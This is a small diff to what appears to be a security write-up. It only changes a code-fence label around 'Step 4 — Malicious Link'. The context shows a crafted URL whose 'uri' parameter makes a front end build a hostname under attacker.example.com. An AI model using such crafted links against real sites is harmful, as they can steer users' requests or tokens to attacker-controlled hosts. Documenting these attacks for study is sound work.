@@ -79,7 +79,7 @@ fclose($fp);
 
 ### Step 4 — Malicious Link
 
-```
+```text
 https://target.example.com/share/endpoint?uri=.attacker.example.com
 # Front-end constructs: https://api.target.example.com.attacker.example.com/
 ```
